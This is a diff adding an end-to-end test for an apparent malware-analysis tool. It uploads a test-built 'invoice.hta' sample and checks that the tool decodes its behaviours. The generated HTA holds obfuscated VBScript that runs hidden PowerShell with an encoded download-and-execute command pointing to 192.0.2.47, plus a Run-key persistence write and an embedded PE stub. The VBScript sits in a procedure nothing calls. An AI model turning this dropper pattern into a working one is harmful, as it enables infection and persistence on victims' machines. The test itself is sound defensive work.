@@ -9770,6 +9770,85 @@ test('the app runs under its security headers, and the policy blocked nothing', 
   expect(blocked).toEqual([])
 })
 
+/**
+ * An HTML Application written for the test. It keeps its code in a procedure nothing calls, so that it would do
+ * nothing even if someone opened it; the addresses are the ones reserved for documentation, the "program" it
+ * carries is a header and zeroes, and the command it hides is put together here from pieces.
+ */
+const harmlessHta = () => {
+  const command = ['IE', 'X (New-Object Net.Web', 'Client).Download', "String('http://192.0.2.47/u/s.ps1')"].join('')
+  const encoded = Buffer.from(command, 'utf16le').toString('base64')
+  const program = Buffer.alloc(470)
+  program.write('MZ', 0, 'latin1')
+  program.writeUInt32LE(0x40, 0x3c)
+  program.write('PE\0\0', 0x40, 'latin1')
+  program.writeUInt16LE(0x14c, 0x44)
+  return [
+    '<html><head><title>Invoice</title>',
+    '<hta:application id="a" windowstate="minimize" showintaskbar="no" border="none" caption="no" />',
+    '<script language="VBScript">Sub NeverCalled()',
+    'window.resizeTo 0, 0',
+    'Set sh = CreateObject("WScr" & "ipt.Sh" & StrReverse("lle"))',
+    'x1 = Chr(112) & "owershell -w hidden -nop -enc "',
+    `x1 = x1 & "${encoded}"`,
+    'sh.Run x1, 0, False',
+    'sh.RegWrite "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater", "upd.exe"',
+    `payload = "${program.toString('base64')}"`,
+    'End Sub</script>',
+    '</head><body></body></html>',
+    '',
+  ].join('\n')
+}
+
+test('a script is read without being run: what it does, decoded, and the program it carries', async () => {
+  test.setTimeout(180_000)
+  await page.setViewportSize({ width: 1440, height: 900 })
+  await openFreshIncidentOf('e2e-script', 'E2E-SCRIPT', 'windows')
+  await openEvidence('Malware Analysis')
+  await page
+    .getByRole('button', { name: 'Upload malware samples' })
+    .locator('input[type=file]')
+    .setInputFiles({ name: 'invoice.hta', mimeType: 'application/hta', buffer: Buffer.from(harmlessHta()) })
+  const samples = page.getByRole('list', { name: 'Samples' })
+  await expect(samples).toContainText('invoice.hta', { timeout: 60_000 })
+  // The program the script carries behind Base64 is a sample of the incident too.
+  await expect(samples).toContainText('payload-1-line-10.exe')
+  await expect(page.getByText('HTML Application (HTA)').first()).toBeVisible()
+  await expect(page.getByText('obfuscated', { exact: true }).first()).toBeVisible()
+
+  const views = page.getByRole('tablist', { name: 'Sample views' })
+  await views.getByRole('tab', { name: /^Script/ }).click()
+  const behaviours = page.getByRole('region', { name: 'Behaviours' })
+  await expect(behaviours).toContainText('Starts a program')
+  await expect(behaviours).toContainText('Stays after a restart (Run key)')
+  await expect(behaviours).toContainText('T1547.001')
+  // What was hidden is shown decoded, and the command behind -EncodedCommand is read.
+  const scripts = page.getByRole('region', { name: 'Scripts' })
+  await expect(scripts).toContainText('CreateObject("WScript.Shell")')
+  await expect(scripts.getByRole('list', { name: 'Scripts of the file' })).toContainText('from -EncodedCommand')
+  await expect(page.getByRole('region', { name: 'Commands it starts' })).toContainText('192.0.2.47/u/s.ps1')
+  await expect(page.getByRole('region', { name: 'Embedded payloads' })).toContainText('PE32 executable')
+  await expect(page.getByRole('region', { name: 'What the file says of itself' })).toContainText('windowstate')
+  await shot('script-view', views)
+  // As written: the source is there beside what was decoded.
+  await scripts.getByRole('button', { name: 'As written', exact: true }).click()
+  await scripts.getByRole('button', { name: 'Every line', exact: true }).click()
+  await expect(scripts).toContainText('StrReverse("lle")')
+  // The address only the decoding shows is an indicator of the sample.
+  await views.getByRole('tab', { name: /^IOC/ }).click()
+  await expect(page.getByText('http://192.0.2.47/u/s.ps1').first()).toBeVisible()
+  // Its analysis opens from the payload.
+  await views.getByRole('tab', { name: /^Script/ }).click()
+  await page
+    .getByRole('region', { name: 'Embedded payloads' })
+    .getByRole('button', { name: 'Open its analysis' })
+    .click()
+  await expect(page.getByText('PE32 executable, Intel 80386').first()).toBeVisible({ timeout: 20_000 })
+
+  expect((await page.request.delete('/api/incidents/e2e-script')).status()).toBe(204)
+  await backToMain()
+})
+
 test('the API is reachable through the same origin', async ({ request }) => {
   const health = await request.get('/api/health')
   expect(health.ok()).toBeTruthy()
